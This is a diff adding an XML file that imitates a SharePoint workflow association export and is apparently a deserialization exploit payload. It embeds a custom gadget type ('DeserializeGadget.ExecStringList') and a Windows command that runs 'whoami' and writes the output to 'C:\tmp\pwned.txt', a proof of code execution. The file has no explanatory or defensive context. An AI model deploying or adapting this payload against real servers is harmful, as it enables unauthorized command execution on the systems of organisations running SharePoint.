@@ -1,0 +1,10 @@
+<?xml version="1.0" encoding="utf-8"?>
+<WorkflowAssociations>
+  <WorkflowAssociation>
+    <object type="Microsoft.SharePoint.Workflow.SPWorkflowAssociation, Microsoft.SharePoint, Version=16.0.0.0, Culture=neutral, PublicKeyToken=71e9bce111e9429c">
+      <fld name="m_updatedProp" type="Codex.SharePoint.DeserializeGadget.ExecStringList, Codex.SharePoint.DeserializeGadget, Version=0.0.0.0, Culture=neutral, PublicKeyToken=aea88760e6e8cc7a">
+        <sFld type="String">mkdir C:\tmp 2&gt;nul &amp; whoami &gt; C:\tmp\pwned.txt</sFld>
+      </fld>
+    </object>
+  </WorkflowAssociation>
+</WorkflowAssociations>
